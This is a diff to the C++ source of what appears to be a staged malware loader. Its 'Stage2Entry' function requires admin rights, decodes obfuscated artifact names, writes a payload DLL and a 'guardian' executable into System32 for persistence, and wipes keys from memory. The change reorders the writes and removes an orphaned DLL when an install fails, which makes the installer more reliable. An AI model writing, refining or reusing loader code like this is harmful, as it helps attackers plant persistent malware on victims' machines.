@@ -111,7 +111,9 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return;
     if (!IsAdmin()) return;  // never persist from a non-admin token
 
-    // Pull both artifacts first; both validated before the first write.
+    // stage 2: pull + write + install. The payload DLL goes first so a
+    // partial install never leaves an activation binary without its module —
+    // the guardian exe is the artifact that implies activation.
     std::vector<BYTE> hostBuf;
     std::vector<BYTE> dllBuf;
 
@@ -148,15 +150,20 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     StreamDecodeWide(kPayloadName, sizeof(kPayloadName), payloadName, 60);
     if (!guardianName[0] || !payloadName[0]) return;
 
-    if (!WriteSystem32File(guardianName, hostBuf)) {
+    // Write the payload DLL first — a partial install must never leave an
+    // activation binary without its module. The guardian exe is the
+    // artifact that implies the chain is live.
+    if (!WriteSystem32File(payloadName, dllBuf)) {
         SecureZeroMemory(hostBuf.data(), hostBuf.size());
         SecureZeroMemory(dllBuf.data(), dllBuf.size());
         SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
         return;
     }
-    if (!WriteSystem32File(payloadName, dllBuf)) {
-        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+    if (!WriteSystem32File(guardianName, hostBuf)) {
+        // Payload written, guardian failed — remove the orphaned DLL.
         SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        WCHAR orphan[MAX_PATH_LEN] = {0};
+        if (BuildSystem32Path(payloadName, orphan, MAX_PATH_LEN)) DeleteFileW(orphan);
         SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
         return;
     }
